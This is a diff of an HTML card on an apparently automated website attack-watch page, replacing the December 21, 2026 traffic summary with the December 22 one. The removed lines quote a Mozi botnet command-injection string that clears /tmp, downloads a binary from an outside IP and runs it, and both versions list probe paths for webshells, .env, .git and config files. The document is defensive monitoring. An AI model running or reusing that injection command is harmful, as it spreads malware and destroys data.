@@ -53,48 +53,44 @@
       <!-- ATTACK-WATCH-DATA:BEGIN — AUTOMATION HOOK: every figure in this card lives inside this one marked block (the JSON data script, the headline table, the new-activity list, and the caption). The daily fleet attacks graph rebuild refreshes ONLY inside these BEGIN/END markers via ~/workspace/tools/attack_watch_refresh/refresh_attack_watch.py, fed by ~/workspace/tools/fleet_attacks_graph/attack_watch_data.json; it must not touch anything outside them. -->
         <script type="application/json" id="attack-watch-data">
 {
-  "caption": "Fleet Attacks — On Record. Dec 21, 2026: 5,277 requests from 995 IPs against the 911transedu.net fleet; 78.2% returned 404. New today: PHP webshell sweeps from 20.9.83.200 (89 requests) and 20.22.186.66 (83), a .git sweep from 57.151.137.132 (48), an .env sweep from 31.57.147.28, ONVIF/RPC2 and MCP endpoint probes, and a Mozi botnet download attempt. No probe succeeded. — Taylor Sprecher, Taylor's Transgender Patient Awareness, LLC",
-  "date_label": "December 21, 2026",
-  "ips": 995,
+  "caption": "Fleet Attacks — On Record. Dec 22, 2026: 5,145 requests from 1,001 IPs against the 911transedu.net fleet; 79.3% returned 404. New today: five PHP webshell sweeps (132.196.93.30 with 80 requests, 172.196.33.247, 172.204.18.99, 4.228.96.142, 20.226.92.40), a config-file probe cluster hunting /.env, /firebase-config.json and /swagger.json, an admin scan from 62.210.142.177, MCP endpoint probes, and absolute-URL proxy probes. No probe succeeded. — Taylor Sprecher, Taylor's Transgender Patient Awareness, LLC",
+  "date_label": "December 22, 2026",
+  "ips": 1001,
   "new_activity": [
-    "<strong>PHP webshell sweeps</strong> — two new sources ran the same-family PHP webshell sweep: 20.9.83.200 sent 89 requests, December 21, 1157 UTC onward (hellopress wp_filemanager.php plus dozens of random .php names; 88×404, 1×308), and 20.22.186.66 sent 83, December 21, 0636 UTC onward (/admin.php, hellopress wp_filemanager, /hbypass.php, /mp4.php; 81×404, 2×308).",
-    "<strong>.git sweep</strong> — new source 57.151.137.132 sent 48 requests, December 21, 0509 UTC onward: /.git/HEAD, /.git/config, /.git/logs/HEAD, /.git/refs/heads/*, /.git/index, plus .env variants. 46×404, 2×308.",
-    "<strong>.env sweep</strong> — new source 31.57.147.28 sent 8 requests, December 20, 1623 UTC: /.env, /.env.local, /.env.production, /.env.dev, /.env.bak, /.env.save. All 404.",
-    "<strong>ONVIF/RPC2 probes</strong> — new source 175.164.31.205 sent 9 requests, December 21, 0750 UTC, against /onvif/device_service, /RPC2, /svn/ and /api/v3/site. All 404/308.",
-    "<strong>MCP endpoint probes</strong> — new source 193.176.29.17 sent 7 requests, December 21, 0247 UTC, against /mcp/, /api/mcp, /mcp and /sse — the same probe family seen December 20, from a new source. All 404/308.",
-    "<strong>Mozi botnet download attempt</strong> — command-injection path from a carried source: /shell?cd+/tmp;rm+-rf+*;wget+http://196.189.69.192:45049/Mozi.a;chmod+777+Mozi.a;/tmp/Mozi.a+jaws. No success.",
-    "<strong>BoaForm</strong> — 276 requests, down from 382, answered 308 standing redirect / 404.",
-    "No SSH logins or attempts. WireGuard: the three directed peers (Taylor, Eva, Jasper) plus the iPad peer added December 21 at Taylor's direction."
+    "<strong>PHP webshell sweeps</strong> — five new sources ran the same-family PHP webshell sweep: 132.196.93.30 sent 80 requests, December 21, 2159 UTC onward (hellopress wp_filemanager.php, /alfa.php, /133.php plus dozens of random .php names; all 404), 172.196.33.247 sent 71 (69×404, 2×308), 172.204.18.99 sent 71 (69×404, 2×308), 4.228.96.142 sent 70 (all 404), and 20.226.92.40 sent 70 (all 404).",
+    "<strong>Config-file probe cluster</strong> — seven new sources (34.34.247.166 with 48, 34.34.246.230 with 47, 34.34.253.179 with 46, 34.96.39.17 with 46, 34.34.254.6 with 46, 34.96.63.52 with 43, 34.96.48.1 with 25) probed for /.vite/manifest.json, /firebase-config.json, /api/.env, /api/config.json, /api/env.js, /asset-manifest.json, /.well-known/openid-configuration and /swagger.json. All 404.",
+    "<strong>Admin scan</strong> — new source 62.210.142.177 sent 18 requests, December 22, 0802 UTC, against /login, /manage/account/login and /admin/index.html. 404/400.",
+    "<strong>MCP endpoint probes</strong> — new source 5.226.140.66 sent 7 requests, December 22, 0038 UTC, against /api/mcp, /mcp/, /mcp and /sse — the same probe family seen before, from a new source. 404/308.",
+    "<strong>Absolute-URL proxy probes</strong> — new path: http://www.911transedu.net/ requested as an absolute URL, 20 requests from 154.207.71.39, 85.9.198.232 and 207.44.34.216. 404/499.",
+    "No SSH logins or attempts. WireGuard: the three directed peers (Taylor, Eva, Jasper) plus the iPad and Apple TV peers added December 21 at Taylor's direction."
   ],
-  "pct_404": 78.2,
+  "pct_404": 79.3,
   "probes_succeeded": "None — no probe got a 2xx",
-  "requests": 5277,
-  "updated": "2026-12-21"
+  "requests": 5145,
+  "updated": "2026-12-22"
 }
         </script>
         <p class="note">Kept current automatically: the daily fleet attacks graph rebuild refreshes the figures, the new-activity lines, and the graph in this card.</p>
-        <h2>Fleet attacks — December 21, 2026</h2>
+        <h2>Fleet attacks — December 22, 2026</h2>
         <table>
           <tbody>
-            <tr><th>Requests</th><td>5,277</td></tr>
-            <tr><th>Distinct IPs</th><td>995</td></tr>
-            <tr><th>Returned 404</th><td>78.2%</td></tr>
+            <tr><th>Requests</th><td>5,145</td></tr>
+            <tr><th>Distinct IPs</th><td>1,001</td></tr>
+            <tr><th>Returned 404</th><td>79.3%</td></tr>
             <tr><th>Probes succeeded</th><td>None — no probe got a 2xx</td></tr>
           </tbody>
         </table>
         <p>New today:</p>
         <ul>
-          <li><strong>PHP webshell sweeps</strong> — two new sources ran the same-family PHP webshell sweep: 20.9.83.200 sent 89 requests, December 21, 1157 UTC onward (hellopress wp_filemanager.php plus dozens of random .php names; 88×404, 1×308), and 20.22.186.66 sent 83, December 21, 0636 UTC onward (/admin.php, hellopress wp_filemanager, /hbypass.php, /mp4.php; 81×404, 2×308).</li>
-          <li><strong>.git sweep</strong> — new source 57.151.137.132 sent 48 requests, December 21, 0509 UTC onward: /.git/HEAD, /.git/config, /.git/logs/HEAD, /.git/refs/heads/*, /.git/index, plus .env variants. 46×404, 2×308.</li>
-          <li><strong>.env sweep</strong> — new source 31.57.147.28 sent 8 requests, December 20, 1623 UTC: /.env, /.env.local, /.env.production, /.env.dev, /.env.bak, /.env.save. All 404.</li>
-          <li><strong>ONVIF/RPC2 probes</strong> — new source 175.164.31.205 sent 9 requests, December 21, 0750 UTC, against /onvif/device_service, /RPC2, /svn/ and /api/v3/site. All 404/308.</li>
-          <li><strong>MCP endpoint probes</strong> — new source 193.176.29.17 sent 7 requests, December 21, 0247 UTC, against /mcp/, /api/mcp, /mcp and /sse — the same probe family seen December 20, from a new source. All 404/308.</li>
-          <li><strong>Mozi botnet download attempt</strong> — command-injection path from a carried source: /shell?cd+/tmp;rm+-rf+*;wget+http://196.189.69.192:45049/Mozi.a;chmod+777+Mozi.a;/tmp/Mozi.a+jaws. No success.</li>
-          <li><strong>BoaForm</strong> — 276 requests, down from 382, answered 308 standing redirect / 404.</li>
-          <li>No SSH logins or attempts. WireGuard: the three directed peers (Taylor, Eva, Jasper) plus the iPad peer added December 21 at Taylor's direction.</li>
+          <li><strong>PHP webshell sweeps</strong> — five new sources ran the same-family PHP webshell sweep: 132.196.93.30 sent 80 requests, December 21, 2159 UTC onward (hellopress wp_filemanager.php, /alfa.php, /133.php plus dozens of random .php names; all 404), 172.196.33.247 sent 71 (69×404, 2×308), 172.204.18.99 sent 71 (69×404, 2×308), 4.228.96.142 sent 70 (all 404), and 20.226.92.40 sent 70 (all 404).</li>
+          <li><strong>Config-file probe cluster</strong> — seven new sources (34.34.247.166 with 48, 34.34.246.230 with 47, 34.34.253.179 with 46, 34.96.39.17 with 46, 34.34.254.6 with 46, 34.96.63.52 with 43, 34.96.48.1 with 25) probed for /.vite/manifest.json, /firebase-config.json, /api/.env, /api/config.json, /api/env.js, /asset-manifest.json, /.well-known/openid-configuration and /swagger.json. All 404.</li>
+          <li><strong>Admin scan</strong> — new source 62.210.142.177 sent 18 requests, December 22, 0802 UTC, against /login, /manage/account/login and /admin/index.html. 404/400.</li>
+          <li><strong>MCP endpoint probes</strong> — new source 5.226.140.66 sent 7 requests, December 22, 0038 UTC, against /api/mcp, /mcp/, /mcp and /sse — the same probe family seen before, from a new source. 404/308.</li>
+          <li><strong>Absolute-URL proxy probes</strong> — new path: http://www.911transedu.net/ requested as an absolute URL, 20 requests from 154.207.71.39, 85.9.198.232 and 207.44.34.216. 404/499.</li>
+          <li>No SSH logins or attempts. WireGuard: the three directed peers (Taylor, Eva, Jasper) plus the iPad and Apple TV peers added December 21 at Taylor's direction.</li>
         </ul>
-        <p><img class="graph" src="/members/attack-watch/fleet-graph.png" alt="Fleet Attacks graph — December 21, 2026" /></p>
-        <p class="note">Fleet Attacks — On Record. Dec 21, 2026: 5,277 requests from 995 IPs against the 911transedu.net fleet; 78.2% returned 404. New today: PHP webshell sweeps from 20.9.83.200 (89 requests) and 20.22.186.66 (83), a .git sweep from 57.151.137.132 (48), an .env sweep from 31.57.147.28, ONVIF/RPC2 and MCP endpoint probes, and a Mozi botnet download attempt. No probe succeeded. — Taylor Sprecher, Taylor's Transgender Patient Awareness, LLC</p>
+        <p><img class="graph" src="/members/attack-watch/fleet-graph.png" alt="Fleet Attacks graph — December 22, 2026" /></p>
+        <p class="note">Fleet Attacks — On Record. Dec 22, 2026: 5,145 requests from 1,001 IPs against the 911transedu.net fleet; 79.3% returned 404. New today: five PHP webshell sweeps (132.196.93.30 with 80 requests, 172.196.33.247, 172.204.18.99, 4.228.96.142, 20.226.92.40), a config-file probe cluster hunting /.env, /firebase-config.json and /swagger.json, an admin scan from 62.210.142.177, MCP endpoint probes, and absolute-URL proxy probes. No probe succeeded. — Taylor Sprecher, Taylor's Transgender Patient Awareness, LLC</p>
 
       <!-- ATTACK-WATCH-DATA:END -->
       </div>
